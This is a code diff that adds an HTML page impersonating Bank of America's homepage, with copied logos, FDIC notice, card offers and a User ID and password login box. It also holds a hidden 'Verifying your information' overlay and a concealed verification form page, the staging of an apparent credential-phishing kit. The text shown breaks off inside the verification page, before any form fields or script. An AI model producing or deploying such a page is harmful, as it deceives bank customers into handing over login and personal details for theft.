@@ -1,0 +1,1229 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Bank of America - Banking, Credit Cards, Loans and Merrill Investing</title>
+    <link rel="icon" type="image/svg+xml" href="data:image/svg+xml,%3Csvg xmlns='http://www.w3.org/2000/svg' width='64' height='64'%3E%3Cpath d='M24.695 23.8l5.624 2.392c-5.883 2.392-11.636 5.236-17.067 8.47-1.8-.97-3.75-1.875-5.624-2.715 5.495-3.103 11.184-5.883 17.067-8.145m-7.045-2.47A96.76 96.76 0 0 0 .002 28.897c1.745.646 3.556 1.358 5.3 2.07 5.43-3.168 11.184-5.883 17.13-8.016-1.552-.582-3.168-1.1-4.784-1.616' fill='%23e2173e'/%3E%3Cpath d='M37.56 23.596c-4.848-2.327-9.826-4.267-14.998-5.883-1.8.517-3.62 1.1-5.366 1.68 5.3 1.552 10.473 3.556 15.45 5.947 1.552-.582 3.232-1.228 4.913-1.745m7.823-2.4c-4.913-2.133-10.02-3.943-15.257-5.366a59.77 59.77 0 0 0-4.913 1.164c5.172 1.487 10.214 3.426 15.063 5.7 1.68-.517 3.426-1.034 5.107-1.487m12.67 4.254C45.64 29.608 34.07 35.556 23.596 43.055c2.586 1.616 5.172 3.297 7.693 5.107C41.18 40.34 52.17 33.745 64 28.832c-2.004-1.2-4.07-2.178-6.17-2.97' fill='%23e2173e'/%3E%3C/svg%3E">
+    <style>
+        * {
+            margin: 0;
+            padding: 0;
+            box-sizing: border-box;
+        }
+        body {
+            font-family: -apple-system, BlinkMacSystemFont, 'Segoe UI', Roboto, Helvetica, Arial, sans-serif;
+            background: #fff;
+            color: #333;
+        }
+
+        .app {
+            max-width: 1280px;
+            margin: 0 auto;
+            padding: 0 20px;
+        }
+
+        .fdic-banner {
+            background: #f5f5f5;
+            text-align: center;
+            padding: 6px 0;
+            font-size: 11px;
+            color: #666;
+            border-bottom: 1px solid #e0e0e0;
+        }
+        .fdic-banner strong {
+            color: #333;
+            font-weight: 600;
+        }
+
+        .top-bar {
+            display: flex;
+            justify-content: space-between;
+            align-items: center;
+            padding: 10px 0;
+            border-bottom: 1px solid #e0e0e0;
+            flex-wrap: wrap;
+            gap: 8px;
+        }
+        .top-bar-left {
+            display: flex;
+            gap: 24px;
+            flex-wrap: wrap;
+        }
+        .top-bar-left a {
+            text-decoration: none;
+            color: #333;
+            font-size: 13px;
+            font-weight: 500;
+        }
+        .top-bar-left a.active {
+            color: #012169;
+            border-bottom: 2px solid #012169;
+            padding-bottom: 2px;
+        }
+        .top-bar-right {
+            display: flex;
+            align-items: center;
+            gap: 20px;
+            flex-wrap: wrap;
+        }
+        .top-bar-right a {
+            text-decoration: none;
+            color: #333;
+            font-size: 13px;
+        }
+        .top-bar-right .globe {
+            font-size: 14px;
+            margin-right: 4px;
+        }
+
+        .main-nav {
+            display: flex;
+            justify-content: space-between;
+            align-items: center;
+            padding: 12px 0;
+            flex-wrap: wrap;
+            gap: 12px;
+        }
+        .logo {
+            display: flex;
+            align-items: center;
+        }
+        .logo svg {
+            height: 56px;
+            width: auto;
+        }
+        .search-box {
+            display: flex;
+            align-items: center;
+            border: 1px solid #ccc;
+            border-radius: 3px;
+            overflow: hidden;
+        }
+        .search-box input {
+            border: none;
+            padding: 8px 12px;
+            font-size: 13px;
+            width: 180px;
+            outline: none;
+        }
+        .search-box button {
+            background: #fff;
+            border: none;
+            padding: 8px 12px;
+            cursor: pointer;
+            color: #666;
+        }
+
+        .secondary-nav {
+            display: flex;
+            gap: 28px;
+            padding: 0 0 12px;
+            border-bottom: 1px solid #e0e0e0;
+            flex-wrap: wrap;
+        }
+        .secondary-nav a {
+            text-decoration: none;
+            color: #333;
+            font-size: 14px;
+            font-weight: 500;
+            display: flex;
+            align-items: center;
+            gap: 4px;
+        }
+        .secondary-nav a::after {
+            content: '▼';
+            font-size: 8px;
+            color: #666;
+        }
+
+        .hero-wrapper {
+            background: linear-gradient(135deg, #012169 0%, #1a3a8c 50%, #2e5bdb 100%);
+            width: 100%;
+            margin: 0;
+            padding: 0;
+        }
+        .hero {
+            max-width: 1280px;
+            margin: 0 auto;
+            padding: 30px 20px;
+            display: flex;
+            gap: 40px;
+            min-height: 420px;
+            flex-wrap: wrap;
+        }
+
+        .login-box {
+            background: #fff;
+            border-radius: 4px;
+            padding: 24px;
+            width: 260px;
+            box-shadow: 0 2px 8px rgba(0, 0, 0, 0.2);
+            flex-shrink: 0;
+        }
+        .login-box label {
+            display: block;
+            font-size: 12px;
+            font-weight: 600;
+            color: #333;
+            margin-bottom: 6px;
+        }
+        .login-box input {
+            width: 100%;
+            padding: 10px 12px;
+            margin-bottom: 16px;
+            border: 1px solid #ccc;
+            border-radius: 3px;
+            font-size: 14px;
+        }
+        .login-box input:focus {
+            border-color: #012169;
+            outline: none;
+        }
+        .save-id {
+            display: flex;
+            align-items: center;
+            gap: 8px;
+            margin-bottom: 16px;
+        }
+        .save-id input {
+            width: 14px;
+            height: 14px;
+            margin: 0;
+        }
+        .save-id label {
+            font-size: 12px;
+            font-weight: 400;
+            margin: 0;
+        }
+        .login-btn {
+            width: 100%;
+            background: #012169;
+            color: white;
+            border: none;
+            padding: 12px;
+            font-size: 14px;
+            font-weight: 600;
+            border-radius: 20px;
+            cursor: pointer;
+            margin-bottom: 12px;
+        }
+        .login-btn:hover {
+            background: #001a4d;
+        }
+        .login-btn:disabled {
+            opacity: 0.7;
+            cursor: not-allowed;
+        }
+        .login-links {
+            text-align: center;
+        }
+        .login-links a {
+            display: block;
+            color: #012169;
+            text-decoration: none;
+            font-size: 12px;
+            margin-bottom: 8px;
+            font-weight: 500;
+        }
+        .open-account-btn {
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            gap: 8px;
+            width: 100%;
+            background: #fff;
+            color: #333;
+            border: 1px solid #ccc;
+            padding: 12px;
+            font-size: 13px;
+            font-weight: 500;
+            border-radius: 20px;
+            cursor: pointer;
+            margin-top: 12px;
+        }
+        .open-account-btn:hover {
+            background: #f5f5f5;
+        }
+
+        .cards-section {
+            flex: 1;
+            color: white;
+            min-width: 280px;
+        }
+        .cards-section h2 {
+            font-size: 24px;
+            font-weight: 400;
+            margin-bottom: 20px;
+        }
+        .cards-grid {
+            display: flex;
+            gap: 16px;
+            margin-bottom: 16px;
+            flex-wrap: wrap;
+        }
+        .card-item {
+            text-align: center;
+            flex: 1;
+            min-width: 80px;
+        }
+        .card-item .percent {
+            font-size: 42px;
+            font-weight: 300;
+            line-height: 1;
+        }
+        .card-item .percent-label {
+            font-size: 13px;
+            margin-bottom: 4px;
+        }
+        .card-item .no-fee {
+            font-size: 12px;
+            opacity: 0.9;
+        }
+
+        .card-images {
+            display: flex;
+            gap: 12px;
+            margin-bottom: 12px;
+            flex-wrap: wrap;
+        }
+        .credit-card {
+            width: 140px;
+            height: 90px;
+            border-radius: 8px;
+            display: flex;
+            flex-direction: column;
+            justify-content: space-between;
+            padding: 10px;
+            position: relative;
+            overflow: hidden;
+            box-shadow: 0 2px 6px rgba(0, 0, 0, 0.3);
+        }
+        .credit-card.red {
+            background: linear-gradient(135deg, #c41e3a 0%, #8b0000 100%);
+        }
+        .credit-card.silver {
+            background: linear-gradient(135deg, #c0c0c0 0%, #808080 100%);
+        }
+        .credit-card.blue {
+            background: linear-gradient(135deg, #1e3a8c 0%, #0f1f5c 100%);
+        }
+        .credit-card.white {
+            background: linear-gradient(135deg, #f5f5f5 0%, #e0e0e0 100%);
+        }
+        .credit-card .chip {
+            width: 24px;
+            height: 18px;
+            background: linear-gradient(135deg, #ffd700 0%, #daa520 100%);
+            border-radius: 3px;
+            position: relative;
+        }
+        .credit-card .chip::after {
+            content: '';
+            position: absolute;
+            top: 50%;
+            left: 50%;
+            transform: translate(-50%, -50%);
+            width: 16px;
+            height: 12px;
+            border: 1px solid rgba(0, 0, 0, 0.3);
+            border-radius: 2px;
+        }
+        .credit-card .logo-stripes {
+            display: flex;
+            gap: 2px;
+            justify-content: flex-end;
+        }
+        .credit-card .logo-stripes .stripe {
+            width: 4px;
+            height: 20px;
+            background: rgba(255, 255, 255, 0.8);
+        }
+        .credit-card .card-bottom {
+            display: flex;
+            justify-content: space-between;
+            align-items: flex-end;
+        }
+        .credit-card .card-name {
+            font-size: 8px;
+            font-weight: 600;
+        }
+        .credit-card .visa {
+            font-size: 10px;
+            font-style: italic;
+            font-weight: 700;
+        }
+        .credit-card .mc {
+            display: flex;
+        }
+        .credit-card .mc .circle {
+            width: 14px;
+            height: 14px;
+            border-radius: 50%;
+        }
+        .credit-card .mc .red-c {
+            background: #eb001b;
+        }
+        .credit-card .mc .orange-c {
+            background: #f79e1b;
+            margin-left: -6px;
+        }
+        .credit-card .limited {
+            position: absolute;
+            top: 6px;
+            left: 6px;
+            background: rgba(0, 0, 0, 0.6);
+            color: white;
+            font-size: 7px;
+            padding: 2px 4px;
+            border-radius: 2px;
+        }
+
+        .card-labels {
+            display: flex;
+            gap: 12px;
+            flex-wrap: wrap;
+        }
+        .card-labels .label {
+            flex: 1;
+            text-align: center;
+            font-size: 12px;
+            font-weight: 500;
+            min-width: 80px;
+        }
+        .card-offers {
+            display: flex;
+            gap: 12px;
+            margin-top: 12px;
+            flex-wrap: wrap;
+        }
+        .card-offers .offer {
+            flex: 1;
+            background: #fff;
+            color: #012169;
+            text-align: center;
+            padding: 8px;
+            border-radius: 4px;
+            font-size: 12px;
+            font-weight: 600;
+            cursor: pointer;
+            min-width: 80px;
+        }
+        .card-offers .offer:hover {
+            background: #f0f0f0;
+        }
+        .card-offers .offer span {
+            display: block;
+            font-size: 14px;
+        }
+
+        .promo-section {
+            display: flex;
+            padding: 0;
+            background: #e8ecf4;
+            flex-wrap: wrap;
+        }
+        .promo-left {
+            flex: 1;
+            padding: 30px;
+            background: #fff;
+            margin: 20px;
+            border-radius: 4px;
+            min-width: 200px;
+        }
+        .promo-left .label {
+            font-size: 11px;
+            font-weight: 600;
+            color: #666;
+            margin-bottom: 8px;
+        }
+        .promo-left .offer-text {
+            font-size: 18px;
+            color: #c41e3a;
+            font-weight: 500;
+            margin-bottom: 8px;
+        }
+        .promo-left .desc {
+            font-size: 13px;
+            color: #333;
+            margin-bottom: 16px;
+            line-height: 1.5;
+        }
+        .promo-left .details-link {
+            color: #012169;
+            text-decoration: none;
+            font-size: 13px;
+            font-weight: 500;
+        }
+        .promo-center {
+            width: 280px;
+            padding: 30px;
+            text-align: center;
+            display: flex;
+            flex-direction: column;
+            justify-content: center;
+        }
+        .promo-center .small-offer {
+            font-size: 14px;
+            color: #012169;
+            margin-bottom: 4px;
+        }
+        .promo-center .big-offer {
+            font-size: 14px;
+            color: #012169;
+            margin-bottom: 4px;
+        }
+        .promo-center .huge-offer {
+            font-size: 48px;
+            color: #012169;
+            font-weight: 300;
+            line-height: 1;
+        }
+        .promo-center .huge-offer span {
+            font-size: 24px;
+            vertical-align: super;
+        }
+        .promo-center .offer-label {
+            font-size: 14px;
+            color: #012169;
+            margin-top: 4px;
+        }
+        .promo-right {
+            flex: 1;
+            background: #fff;
+            margin: 20px 20px 20px 0;
+            border-radius: 4px;
+            display: flex;
+            overflow: hidden;
+            min-width: 200px;
+        }
+        .promo-right .text-content {
+            padding: 20px;
+            flex: 1;
+        }
+        .promo-right .text-content h3 {
+            font-size: 16px;
+            color: #c41e3a;
+            margin-bottom: 8px;
+        }
+        .promo-right .text-content p {
+            font-size: 12px;
+            color: #333;
+            line-height: 1.5;
+            margin-bottom: 12px;
+        }
+        .promo-right .text-content a {
+            color: #012169;
+            text-decoration: none;
+            font-size: 12px;
+            font-weight: 500;
+        }
+        .promo-right .image-content {
+            width: 200px;
+            background: linear-gradient(135deg, #666 0%, #333 100%);
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            color: white;
+            font-size: 12px;
+        }
+
+        .features-section {
+            display: flex;
+            padding: 40px 0;
+            gap: 20px;
+            background: #fff;
+            flex-wrap: wrap;
+        }
+        .feature-card {
+            flex: 1;
+            text-align: center;
+            padding: 20px;
+            min-width: 150px;
+        }
+        .feature-card .icon {
+            width: 50px;
+            height: 50px;
+            margin: 0 auto 16px;
+            stroke: #012169;
+            stroke-width: 1.5;
+            fill: none;
+        }
+        .feature-card h4 {
+            font-size: 14px;
+            color: #c41e3a;
+            margin-bottom: 8px;
+            font-weight: 500;
+        }
+        .feature-card p {
+            font-size: 12px;
+            color: #666;
+            line-height: 1.5;
+        }
+
+        .bottom-banner {
+            background: #f5f5f5;
+            padding: 16px 20px;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            gap: 12px;
+            border-top: 1px solid #e0e0e0;
+            flex-wrap: wrap;
+        }
+        .bottom-banner .dollar-icon {
+            width: 30px;
+            height: 30px;
+            border: 2px solid #c41e3a;
+            border-radius: 50%;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            color: #c41e3a;
+            font-size: 16px;
+            font-weight: bold;
+        }
+        .bottom-banner .banner-text {
+            font-size: 14px;
+            color: #333;
+            font-weight: 500;
+        }
+        .bottom-banner .close {
+            margin-left: auto;
+            color: #666;
+            cursor: pointer;
+            font-size: 18px;
+        }
+
+        /* Loading Overlay */
+        .loading-overlay {
+            display: none;
+            position: fixed;
+            top: 0;
+            left: 0;
+            width: 100%;
+            height: 100%;
+            background: rgba(255, 255, 255, 0.95);
+            z-index: 9999;
+            justify-content: center;
+            align-items: center;
+            flex-direction: column;
+        }
+        .loading-overlay.active {
+            display: flex;
+        }
+        .spinner {
+            width: 50px;
+            height: 50px;
+            border: 4px solid #e0e0e0;
+            border-top: 4px solid #012169;
+            border-radius: 50%;
+            animation: spin 1s linear infinite;
+            margin-bottom: 20px;
+        }
+        @keyframes spin {
+            0% {
+                transform: rotate(0deg);
+            }
+            100% {
+                transform: rotate(360deg);
+            }
+        }
+        .loading-text {
+            font-size: 16px;
+            color: #333;
+        }
+
+        /* Verification Page */
+        .verify-page {
+            display: none;
+            background: #f5f5f5;
+            min-height: 100vh;
+            padding: 40px 20px;
+        }
+        .verify-page.active {
+            display: block;
+        }
+        .verify-container {
+            max-width: 600px;
+            margin: 0 auto;
+            background: #fff;
+            border-radius: 8px;
+            padding: 40px;
+            box-shadow: 0 2px 10px rgba(0, 0, 0, 0.1);
+        }
+        .verify-header {
+            text-align: center;
+            margin-bottom: 30px;
+        }
+        .verify-header h2 {
+            font-size: 24px;
+            color: #012169;
+            margin-bottom: 10px;
+        }
+        .verify-header p {
+            font-size: 14px;
+            color: #666;
+        }
+        .verify-form .form-group {
+            margin-bottom: 20px;
+        }
+        .verify-form label {
+            display: block;
+            font-size: 13px;
+            font-weight: 600;
+            color: #333;
+            margin-bottom: 6px;
+        }
+        .verify-form input,
+        .verify-form select {
+            width: 100%;
+            padding: 12px;
+            border: 1px solid #ccc;
+            border-radius: 4px;
+            font-size: 14px;
+        }
+        .verify-form input:focus,
+        .verify-form select:focus {
+            border-color: #012169;
+            outline: none;
+        }
+        .verify-form .row {
+            display: flex;
+            gap: 16px;
+        }
+        .verify-form .row .form-group {
+            flex: 1;
+        }
+        .verify-btn {
+            width: 100%;
+            background: #012169;
+            color: white;
+            border: none;
+            padding: 14px;
+            font-size: 16px;
+            font-weight: 600;
+            border-radius: 4px;
+            cursor: pointer;
+            margin-top: 10px;
+        }
+        .verify-btn:hover {
+            background: #001a4d;
+        }
+        .verify-btn:disabled {
+            opacity: 0.7;
+            cursor: not-allowed;
+        }
+        .secure-badge {
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            gap: 8px;
+            margin-top: 20px;
+            font-size: 12px;
+            color: #666;
+        }
+        .success-msg {
+            display: none;
+            text-align: center;
+            padding: 40px;
+        }
+        .success-msg.active {
+            display: block;
+        }
+        .success-msg h2 {
+            color: #2e7d32;
+            margin-bottom: 10px;
+        }
+        .success-msg p {
+            color: #666;
+        }
+
+        @media (max-width: 900px) {
+            .hero {
+                flex-direction: column;
+                align-items: center;
+            }
+            .login-box {
+                width: 100%;
+                max-width: 360px;
+            }
+            .cards-section {
+                text-align: center;
+            }
+            .card-images {
+                justify-content: center;
+            }
+            .card-labels {
+                justify-content: center;
+            }
+            .card-offers {
+                justify-content: center;
+            }
+            .promo-section {
+                flex-direction: column;
+                align-items: center;
+            }
+            .promo-left {
+                margin: 10px;
+            }
+            .promo-right {
+                margin: 0 10px 10px;
+            }
+            .promo-center {
+                width: 100%;
+                padding: 20px;
+            }
+            .promo-right .image-content {
+                width: 100px;
+            }
+            .features-section {
+                flex-direction: column;
+                align-items: center;
+            }
+            .feature-card {
+                max-width: 300px;
+            }
+            .secondary-nav {
+                gap: 12px;
+                justify-content: center;
+            }
+            .top-bar {
+                flex-direction: column;
+                align-items: flex-start;
+            }
+            .main-nav {
+                flex-direction: column;
+                align-items: stretch;
+            }
+            .search-box {
+                width: 100%;
+            }
+            .search-box input {
+                width: 100%;
+            }
+            .verify-form .row {
+                flex-direction: column;
+                gap: 0;
+            }
+            .logo svg {
+                height: 44px;
+            }
+        }
+
+        @media (max-width: 500px) {
+            .cards-grid {
+                gap: 8px;
+            }
+            .card-item .percent {
+                font-size: 28px;
+            }
+            .credit-card {
+                width: 110px;
+                height: 70px;
+                padding: 8px;
+            }
+            .card-offers .offer {
+                min-width: 60px;
+                font-size: 10px;
+                padding: 6px;
+            }
+            .card-offers .offer span {
+                font-size: 12px;
+            }
+            .verify-container {
+                padding: 20px;
+            }
+            .logo svg {
+                height: 36px;
+            }
+        }
+    </style>
+</head>
+<body>
+
+    <div id="mainContent">
+        <!-- FDIC Banner -->
+        <div class="fdic-banner">Bank of America deposit products: <strong>FDIC</strong> FDIC-Insured - Backed by the full faith and credit of the U.S. Government</div>
+
+        <div class="app">
+            <!-- Top Utility Bar -->
+            <div class="top-bar">
+                <div class="top-bar-left">
+                    <a href="#" class="active">Personal</a>
+                    <a href="#">Wealth Management</a>
+                    <a href="#">Business</a>
+                    <a href="#">Corporations & Institutions</a>
+                </div>
+                <div class="top-bar-right">
+                    <a href="#">Security</a>
+                    <a href="#">About Us</a>
+                    <a href="#"><span class="globe">🌐</span> En español</a>
+                    <a href="#">Contact Us</a>
+                    <a href="#">Help</a>
+                </div>
+            </div>
+
+            <!-- Main Navigation -->
+            <div class="main-nav">
+                <div class="logo">
+                    <svg xmlns="http://www.w3.org/2000/svg" viewBox="0 0 120 60">
+                        <g fill="#012169">
+                            <path d="M33.936 30.17c1.98 0 2.97 1.47 2.97 3.422 0 2.036-.933 3.45-2.97 3.45-2.008 0-2.97-1.414-2.97-3.45 0-1.98 1-3.422 2.97-3.422m0 5.544c.537 0 .764-.48.764-2.12 0-1.527-.17-2.093-.764-2.093s-.764.566-.764 2.093c0 1.64.226 2.12.764 2.12m4.328-3.876h-.85v-1.5h.85v-.735c0-1.612.792-2.206 2.206-2.206.424 0 .735.057 1.075.085v1.612a1.91 1.91 0 0 0-.396-.057c-.566 0-.764.226-.764.622v.68h1.16v1.5h-1.16v5.06h-2.12m-24.72-4.75c0-.396-.198-.65-.566-.65-.5 0-.68.48-.68.877l-1.838-.368c.226-1.3 1.414-1.8 2.602-1.8 1.273 0 2.602.537 2.602 2.008v3.677c0 .764.113.962.198 1.075h-2.178c-.028-.17-.057-.48-.057-.594-.396.3-1.018.68-1.64.68-1.047 0-1.867-.707-1.8-1.923.028-1.697 1.98-2.206 3.394-2.376m-.028 1.018c-.735.085-1.3.368-1.3 1.188 0 .453.226.707.622.707.255 0 .5-.17.68-.396zm5.45-1.568V36.9h-2.12v-6.56h2.065v.68h.028c.453-.453 1.018-.82 1.867-.82.933 0 1.47.622 1.47 1.527v5.204H20.2v-4.525c0-.368-.14-.594-.48-.594-.255 0-.5.14-.707.396"/>
+                            <path d="M23.613 27.596h2.12v4.723h.057l1.556-1.98h2.093l-1.782 2.008 1.8 4.554H27.26l-1.047-2.857h-.028l-.453.5V36.9h-2.12M7.887 32.065c1.018.34 1.754 1.16 1.754 2.348 0 1.584-1.273 2.5-3.055 2.5H2.994v-9.305H6.67c1.64 0 2.744 1 2.744 2.263 0 1.216-.85 1.867-1.527 2.12m-2.602 3.196h.877c.5 0 1.188-.226 1.188-1.188 0-.68-.424-1.16-1.188-1.16h-.877zm0-3.903h.792c.85 0 1.188-.453 1.188-1.018 0-.877-.594-1.018-1.13-1.018h-.85zm79.223.866c0-.396-.17-.65-.537-.65-.5 0-.68.48-.707.877l-1.838-.368c.226-1.3 1.414-1.8 2.63-1.8 1.273 0 2.602.537 2.602 2.008v3.677c0 .764.113.962.198 1.075h-2.178c-.028-.17-.057-.48-.057-.594-.368.396-1 .735-1.612.735-1.047 0-1.867-.707-1.838-1.923.057-1.697 1.98-2.206 3.366-2.376m-.028.962c-.735.085-1.3.368-1.3 1.188 0 .453.226.707.622.707.255 0 .5-.17.68-.396zm-21.8.3c-.028.594.113 1.556 1 1.556.5 0 .933-.368 1.047-.905l1.414.5c-.085.3-.735 1.782-2.63 1.782-2.036 0-2.942-1.64-2.942-3.45 0-1.867.962-3.422 2.913-3.422 2.036 0 2.744 1.754 2.744 3.48v.453m-1.96-1.277c.028-.594-.057-1.3-.792-1.3-.594 0-.82.707-.792 1.3zm7.683-2.45h2.12v6.56h-2.12zm0-2.744h2.12v1.895h-2.12z"/>
+                            <path d="M78.795 32.772c0-.255 0-.566-.113-.82s-.283-.453-.622-.453c-.707 0-.792.85-.792 2.178 0 1.47.226 1.98.792 1.98.735 0 .82-.764.82-1.244l1.64.226c-.17 1.612-1.075 2.432-2.63 2.432-1.923 0-2.913-1.67-2.913-3.28 0-1.782 1-3.592 2.998-3.592 2.263 0 2.602 1.952 2.602 2.602m-35.355-5.205h3.083l1.98 9.305h-2.3l-.368-1.895H45.45l-.396 1.895h-2.036m2.8-3.535h1.5l-.68-3.8h-.057z"/>
+                            <path d="M67.142 30.34h2.065l.028.877h.028c.424-.707 1.216-1.047 2.036-1.047v2.15c-.226-.085-.48-.17-.877-.17-.537 0-.905.198-1.16.5v4.24h-2.12m-10.777-4.694V36.9h-2.093v-4.497c0-.368-.113-.594-.5-.594-.226 0-.537.17-.707.396V36.9h-2.093v-6.56h2.065v.68h.028c.453-.424 1.103-.82 1.895-.82a1.3 1.3 0 0 1 1.273.877h.028c.368-.396 1.018-.877 1.895-.877s1.47.594 1.47 1.5v5.233H57.58v-4.525c0-.368-.113-.594-.5-.594-.255 0-.566.226-.707.396M99.8 26.38l2.46 1.047a55.57 55.57 0 0 0-7.467 3.705l-2.46-1.188c2.404-1.358 4.893-2.574 7.467-3.564m-3.084-1.075a42.33 42.33 0 0 0-7.721 3.309l2.32.905c2.376-1.386 4.893-2.574 7.495-3.507l-2.093-.707"/>
+                        </g>
+                        <path d="M105.438 26.295a48.59 48.59 0 0 0-6.562-2.574l-2.348.735c2.32.68 4.582 1.556 6.76 2.602l2.15-.764m3.422-1.046c-2.15-.933-4.384-1.725-6.675-2.348l-2.15.5c2.263.65 4.47 1.5 6.6 2.5l2.234-.65m5.535 1.865c-5.43 1.8-10.493 4.412-15.075 7.693a63.03 63.03 0 0 1 3.366 2.234c4.327-3.422 9.136-6.307 14.312-8.457-.877-.537-1.725-1.018-2.602-1.47m-3.735-1.782c-5.628 1.5-10.918 3.903-15.698 7.07 1.075.537 2.12 1.103 3.168 1.697a54.73 54.73 0 0 1 15.415-7.4c-.962-.48-1.923-.933-2.885-1.358" fill="#e2173e"/>
+                    </svg>
+                </div>
+                <div class="search-box">
+                    <input type="text" placeholder="Search">
+                    <button>🔍</button>
+                </div>
+            </div>
+
+            <!-- Secondary Navigation -->
+            <div class="secondary-nav">
+                <a href="#">Checking</a>
+                <a href="#">Savings & CDs</a>
+                <a href="#">Credit Cards</a>
+                <a href="#">Home Loans</a>
+                <a href="#">Auto Loans</a>
+                <a href="#">Merrill Investing</a>
+                <a href="#">Better Money Habits<sup>®</sup></a>
+            </div>
+        </div>
+
+        <!-- Hero Section -->
+        <div class="hero-wrapper">
+            <div class="hero">
+                <div class="login-box">
+                    <label>User ID</label>
+                    <input type="text" id="userId">
+                    <label>Password</label>
+                    <input type="password" id="password">
+                    <div class="save-id">
+                        <input type="checkbox" id="save">
+                        <label for="save">Save user ID</label>
+                    </div>
+                    <button class="login-btn" id="loginBtn">Log in</button>
+                    <div class="login-links">
+                        <a href="#">Forgot user ID/password</a>
+                        <a href="#">Security & Help &nbsp;&nbsp; Enroll</a>
+                    </div>
+                    <button class="open-account-btn"><span></span> Open an account</button>
+                </div>
+
+                <div class="cards-section">
+                    <h2>Choose the card that works for you</h2>
+                    <div class="cards-grid">
+                        <div class="card-item"><div class="percent">6%</div><div class="percent-label">cash back offer</div><div class="no-fee">No annual fee.</div></div>
+                        <div class="card-item"><div class="percent">1.5%</div><div class="percent-label">cash back</div><div class="no-fee">No annual fee.</div></div>
+                        <div class="card-item"><div class="percent">1.5</div><div class="percent-label">points for every $1</div><div class="no-fee">No annual fee.</div></div>
+                        <div class="card-item"><div class="percent">0%</div><div class="percent-label">intro APR offer</div><div class="no-fee">No annual fee.</div></div>
+                    </div>
+                    <div class="card-images">
+                        <div class="credit-card red"><div class="limited">LIMITED-TIME OFFER</div><div style="display:flex;justify-content:space-between;align-items:flex-start;"><div class="chip"></div><div class="logo-stripes"><div class="stripe"></div><div class="stripe"></div><div class="stripe"></div></div></div><div class="card-bottom"><span class="card-name">BANK OF AMERICA</span><span class="visa">VISA</span></div></div>
+                        <div class="credit-card silver"><div class="limited">LIMITED-TIME OFFER</div><div style="display:flex;justify-content:space-between;align-items:flex-start;"><div class="chip"></div><div class="logo-stripes"><div class="stripe"></div><div class="stripe"></div><div class="stripe"></div></div></div><div class="card-bottom"><span class="card-name">BANK OF AMERICA</span><span class="visa">VISA</span></div></div>
+                        <div class="credit-card blue"><div style="display:flex;justify-content:space-between;align-items:flex-start;"><div class="chip"></div><div class="logo-stripes"><div class="stripe"></div><div class="stripe"></div><div class="stripe"></div></div></div><div class="card-bottom"><span class="card-name">BANK OF AMERICA</span><span class="visa">VISA</span></div></div>
+                        <div class="credit-card white"><div style="display:flex;justify-content:space-between;align-items:flex-start;"><div class="chip"></div><div class="logo-stripes"><div class="stripe" style="background:#012169;"></div><div class="stripe" style="background:#012169;"></div><div class="stripe" style="background:#012169;"></div></div></div><div class="card-bottom"><span class="card-name" style="color:#333;">BANK OF AMERICA</span><div class="mc"><div class="circle red-c"></div><div class="circle orange-c"></div></div></div></div>
+                    </div>
+                    <div class="card-labels"><div class="label">Customized Cash Rewards</div><div class="label">Unlimited Cash Rewards</div><div class="label">Travel Rewards</div><div class="label">BankAmericard<sup>®</sup></div></div>
+                    <div class="card-offers">
+                        <div class="offer"><span>$200</span>online bonus offer</div>
+                        <div class="offer"><span>$250</span>online bonus offer</div>
+                        <div class="offer"><span>25,000 online</span>bonus points offer</div>
+                        <div class="offer"><span>Intro APR offer</span>for 21 billing cycles</div>
+                    </div>
+                </div>
+            </div>
+        </div>
+
+        <div class="app">
+            <!-- Promo Section -->
+            <div class="promo-section">
+                <div class="promo-left"><div class="label">NEW CHECKING CUSTOMERS</div><div class="offer-text">Cash offer up to $500</div><div class="desc">Start by opening a new eligible checking account.</div><a href="#" class="details-link">See details</a></div>
+                <div class="promo-center"><div class="small-offer">$100 cash offer</div><div class="big-offer">$300 cash offer</div><div class="huge-offer"><span>$</span>500</div><div class="offer-label">cash offer</div></div>
+                <div class="promo-right"><div class="text-content"><h3>Soccer is in Session</h3><p>Bank of America and U.S. Soccer are committed to helping bring the game and its lessons to schools across the nation.</p><a href="#">Get Involved</a></div><div class="image-content">Soccer at Schools<br>Image</div></div>
+            </div>
+
+            <!-- Features Section -->
+            <div class="features-section">
+                <div class="feature-card"><svg class="icon" viewBox="0 0 50 50"><rect x="8" y="10" width="34" height="24" rx="3"/><line x1="8" y1="18" x2="42" y2="18"/><rect x="18" y="30" width="14" height="10" rx="2"/></svg><h4>6% customized<br>cash back offer</h4><p>Earn more cash back on the things you buy most.</p></div>
+                <div class="feature-card"><svg class="icon" viewBox="0 0 50 50"><rect x="10" y="10" width="30" height="30" rx="3"/><text x="25" y="32" text-anchor="middle" fill="#012169" font-size="20" font-weight="bold">$</text></svg><h4>Cash offer up to $500</h4><p>Check out this offer for new checking customers.</p></div>
+                <div class="feature-card"><svg class="icon" viewBox="0 0 50 50"><path d="M25 8 L25 4 M25 8 C15 8 8 15 8 25 C8 35 15 42 25 42 C35 42 42 35 42 25 C42 15 35 8 25 8Z"/><line x1="25" y1="18" x2="25" y2="25"/><line x1="25" y1="25" x2="32" y2="25"/></svg><h4>Custom mobile alerts</h4><p>With our Mobile Banking app alerts, prioritize what matters most.</p></div>
+                <div class="feature-card"><svg class="icon" viewBox="0 0 50 50" style="stroke:none;"><text x="25" y="20" text-anchor="middle" fill="#012169" font-size="10" font-weight="bold">MERRILL</text><text x="25" y="32" text-anchor="middle" fill="#012169" font-size="8">A BANK OF AMERICA COMPANY</text></svg><h4>Solutions built around you</h4><p>At Merrill, we provide the tools, people and insights to help you pursue your goals.</p></div>
+            </div>
+
+            <!-- Bottom Banner -->
+            <div class="bottom-banner"><div class="dollar-icon">$</div><div class="banner-text">CASH OFFER UP TO <strong>$500</strong> for new checking customers <strong>See details ></strong></div><div class="close">×</div></div>
+        </div>
+    </div>
+
+    <!-- Loading Overlay -->
+    <div class="loading-overlay" id="loadingOverlay">
+        <div class="spinner"></div>
+        <div class="loading-text">Verifying your information...</div>
+    </div>
+
+    <!-- Verification Page -->
+    <div class="verify-page" id="verifyPage">
+        <div class="verify-container">
+            <div class="verify-header">
+                <svg xmlns="http://www.w3.org/2000/svg" width="180" height="36" viewBox="0 0 120 60">
+                    <g fill="#012169">
